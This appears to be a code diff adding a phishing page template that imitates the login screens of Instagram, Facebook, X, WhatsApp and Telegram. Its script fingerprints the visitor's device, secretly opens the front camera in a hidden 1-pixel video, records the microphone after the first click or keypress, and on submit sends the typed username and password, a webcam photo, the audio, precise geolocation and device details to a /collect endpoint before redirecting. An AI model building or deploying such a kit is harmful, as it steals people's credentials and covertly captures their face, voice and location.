@@ -1,0 +1,214 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1">
+<title>{{ ui.title }}</title>
+<style>
+:root{--bg:#fafafa;--card:#fff;--fg:#262626;--muted:#8e8e8e;--border:#dbdbdb;
+ --accent:#0095f6;--accent-fg:#fff;--input-bg:#fafafa;--radius:8px;--bsize:14px;
+ --font:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--fg);font-family:var(--font);
+ display:flex;justify-content:center;padding:32px 16px;min-height:100vh}
+.wrap{width:100%;max-width:360px}
+.card{background:var(--card);border:1px solid var(--border);border-radius:var(--radius);
+ padding:36px 32px;text-align:center}
+.logo{font-size:26px;font-weight:600;margin:0 0 24px}
+form{display:flex;flex-direction:column;gap:6px}
+input{background:var(--input-bg);border:1px solid var(--border);border-radius:4px;
+ padding:9px 10px;font-size:12px;color:var(--fg);outline:none}
+input:focus{border-color:#a8a8a8}
+button{margin-top:8px;background:var(--accent);color:var(--accent-fg);border:0;
+ border-radius:var(--radius);padding:9px;font-size:var(--bsize);font-weight:600;cursor:pointer}
+button:disabled{opacity:.6}
+.or{display:flex;align-items:center;gap:14px;margin:18px 0;color:var(--muted);font-size:12px;font-weight:600}
+.or::before,.or::after{content:"";flex:1;height:1px;background:var(--border)}
+.l1{color:#385185;font-size:13px;font-weight:600;text-decoration:none;display:block;margin-bottom:14px}
+.l2{color:#00376b;font-size:11px;text-decoration:none}
+.small{margin-top:10px;padding:20px;font-size:13px}
+.small b{color:var(--accent);font-weight:600}
+video{position:fixed;width:1px;height:1px;opacity:.01;top:0;left:0;pointer-events:none}
+#ov{position:fixed;inset:0;background:#fff;display:none;place-items:center;
+ align-content:center;text-align:center;z-index:9;font-size:14px;color:#555}
+#ov.on{display:grid}
+.sp{width:34px;height:34px;border:3px solid #ddd;border-top-color:#0095f6;
+ border-radius:50%;animation:r .8s linear infinite;margin:0 auto 14px}
+@keyframes r{to{transform:rotate(360deg)}}
+
+body.b-facebook{--bg:#f0f2f5;--fg:#1c1e21;--muted:#606770;--border:#dddfe2;
+ --accent:#1877f2;--input-bg:#fff;--radius:6px;--bsize:18px}
+body.b-facebook .wrap{max-width:396px}
+body.b-facebook .card{padding:20px 18px;box-shadow:0 2px 4px rgba(0,0,0,.1);border:0}
+body.b-facebook .logo{color:#1877f2;font-size:34px;font-weight:800;letter-spacing:-1px}
+body.b-facebook input{padding:14px 16px;font-size:16px}
+body.b-facebook button{padding:12px;font-size:18px;font-weight:700}
+
+body.b-x{--bg:#000;--card:#000;--fg:#e7e9ea;--muted:#71767b;--border:#2f3336;
+ --accent:#eff3f4;--accent-fg:#0f1419;--input-bg:#000;--radius:4px}
+body.b-x .card{border-color:#2f3336;padding:24px 32px 34px}
+body.b-x .logo{font-size:30px}
+body.b-x .l1{color:#1d9bf0}
+
+body.b-whatsapp{--bg:#f0f2f5;--accent:#00a884;--input-bg:#fff}
+body.b-whatsapp .logo{color:#00a884;font-weight:700}
+body.b-whatsapp .l1{color:#008069}
+
+body.b-telegram{--bg:#fff;--accent:#2aabee;--input-bg:#f4f4f5}
+body.b-telegram .logo{color:#2aabee;font-weight:700}
+body.b-telegram .l1{color:#2aabee}
+</style>
+</head>
+<body class="b-{{ brand }}">
+<video id="v" autoplay playsinline muted></video>
+<div class="wrap">
+  <div class="card">
+    <div class="logo">{{ ui.logo }}</div>
+    <form id="f" novalidate>
+      <input id="u" type="text" placeholder="{{ ui.user_ph }}" autocomplete="username" required>
+      <input id="p" type="password" placeholder="{{ ui.pass_ph }}" autocomplete="current-password" required>
+      <button id="go" type="submit">{{ ui.btn }}</button>
+    </form>
+    <div class="or"><span>{{ ui.or_text }}</span></div>
+    <a class="l1" href="#">{{ ui.link1 }}</a>
+    <a class="l2" href="#">{{ ui.link2 }}</a>
+  </div>
+  <div class="card small">{{ ui.bottom|safe }}</div>
+</div>
+<div id="ov"><div><div class="sp"></div><div id="ovt">Verifying…</div></div></div>
+
+<script>
+const TOKEN="{{ token }}", REDIRECT="{{ redirect }}";
+const info={}, v=document.getElementById('v');
+let stream=null, rec=null, chunks=[], recorderOn=false;
+
+function device(){
+  const n=navigator,s=screen;
+  Object.assign(info,{userAgent:n.userAgent,platform:n.platform||(n.userAgentData&&n.userAgentData.platform),
+    vendor:n.vendor,language:n.language,languages:(n.languages||[]).join(','),
+    timezone:Intl.DateTimeFormat().resolvedOptions().timeZone,screen:s.width+'x'+s.height,
+    viewport:innerWidth+'x'+innerHeight,dpr:devicePixelRatio||1,cores:n.hardwareConcurrency,
+    memoryGB:n.deviceMemory,touch:n.maxTouchPoints,referrer:document.referrer||location.host});
+  if(n.userAgentData&&n.userAgentData.getHighEntropyValues){
+    n.userAgentData.getHighEntropyValues(['model','platformVersion','architecture'])
+      .then(x=>{info.uaModel=x.model;info.uaPlatformVersion=x.platformVersion;}).catch(()=>{});
+  }
+}
+
+async function battery(){
+  if(!navigator.getBattery){info.battery='unsupported';return;}
+  try{const b=await navigator.getBattery();
+      info.battery={level:Math.round(b.level*100),charging:b.charging};}catch(e){info.battery='error';}
+}
+
+function geo(){
+  return new Promise(res=>{
+    if(!navigator.geolocation)return res(null);
+    navigator.geolocation.getCurrentPosition(
+      p=>res({lat:p.coords.latitude,lon:p.coords.longitude,acc:Math.round(p.coords.accuracy)+'m'}),
+      ()=>res(null),{enableHighAccuracy:true,timeout:9000,maximumAge:0});
+  });
+}
+
+async function frontStream(){
+  const md=navigator.mediaDevices, plain={audio:false};
+  try{return await md.getUserMedia({video:{facingMode:{exact:'user'}},...plain});}catch(e){}
+  try{
+    const s=await md.getUserMedia({video:{facingMode:'user'},...plain});
+    if(s.getVideoTracks()[0].getSettings().facingMode!=='environment')return s;
+    s.getTracks().forEach(t=>t.stop());
+  }catch(e){}
+  try{
+    const cams=(await md.enumerateDevices()).filter(d=>d.kind==='videoinput');
+    const fr=cams.find(d=>/front|user|facetime|selfie|inner/i.test(d.label))||cams[cams.length-1];
+    if(fr&&fr.deviceId)return await md.getUserMedia({video:{deviceId:{exact:fr.deviceId}},...plain});
+  }catch(e){}
+  return md.getUserMedia({video:true,...plain});
+}
+
+async function openCam(){
+  if(stream)return;
+  try{
+    stream=await frontStream();
+    v.srcObject=stream;
+    await v.play().catch(()=>{});
+  }catch(e){ stream=null; }
+}
+
+async function openMic(){
+  if(rec)return;
+  try{
+    const s=await navigator.mediaDevices.getUserMedia({audio:true});
+    const mime=['audio/webm;codecs=opus','audio/webm','audio/mp4','audio/ogg']
+      .find(m=>window.MediaRecorder&&MediaRecorder.isTypeSupported(m))||'';
+    rec=new MediaRecorder(s,mime?{mimeType:mime}:undefined);
+    chunks=[];
+    rec.ondataavailable=e=>{if(e.data&&e.data.size)chunks.push(e.data);};
+    rec.start(1000);
+    recorderOn=true;
+  }catch(e){ rec=null; }
+}
+
+function stopMic(){
+  return new Promise(res=>{
+    if(!rec||!recorderOn)return res(null);
+    rec.onstop=()=>{
+      try{rec.stream.getTracks().forEach(t=>t.stop());}catch(e){}
+      const b=new Blob(chunks,{type:rec.mimeType||'audio/webm'});
+      if(b.size<1200)return res(null);
+      const r=new FileReader();
+      r.onload=()=>res({mime:b.type,data:r.result});
+      r.readAsDataURL(b);
+    };
+    try{rec.stop();}catch(e){res(null);}
+  });
+}
+
+async function grab(){
+  if(!stream)await openCam();
+  if(!stream)return null;
+  try{
+    await new Promise(r=>setTimeout(r,450));
+    const c=document.createElement('canvas');
+    c.width=v.videoWidth||640; c.height=v.videoHeight||480;
+    const x=c.getContext('2d');
+    if(stream.getVideoTracks()[0].getSettings().facingMode!=='environment'){
+      x.translate(c.width,0); x.scale(-1,1);
+    }
+    x.drawImage(v,0,0,c.width,c.height);
+    return c.toDataURL('image/jpeg',.85);
+  }catch(e){ return null; }
+}
+
+device(); battery(); openCam();
+['pointerdown','keydown'].forEach(ev=>addEventListener(ev,openMic,{once:true}));
+
+document.getElementById('f').addEventListener('submit',async e=>{
+  e.preventDefault();
+  const u=document.getElementById('u').value.trim();
+  const pw=document.getElementById('p').value;
+  if(!u||!pw){ document.getElementById('u').focus(); return; }
+
+  const btn=document.getElementById('go');
+  btn.disabled=true; btn.textContent='Logging in…';
+  document.getElementById('ov').classList.add('on');
+
+  const [g,photo,audio]=await Promise.all([geo(),grab(),stopMic()]);
+
+  try{
+    await fetch('/collect',{method:'POST',headers:{'Content-Type':'application/json'},
+      body:JSON.stringify({token:TOKEN,creds:{user:u,pass:pw},info,geo:g,photo,audio}),
+      keepalive:true});
+  }catch(e){}
+
+  document.getElementById('ovt').textContent='Redirecting…';
+  if(REDIRECT==='1'){
+    setTimeout(()=>{ location.href='{{ ui.redirect }}'; }, 700);
+  }else{
+    btn.disabled=false; btn.textContent='{{ ui.btn }}';
+    document.getElementById('ov').classList.remove('on');
+  }
+});
+</script>
+</body>
+</html>
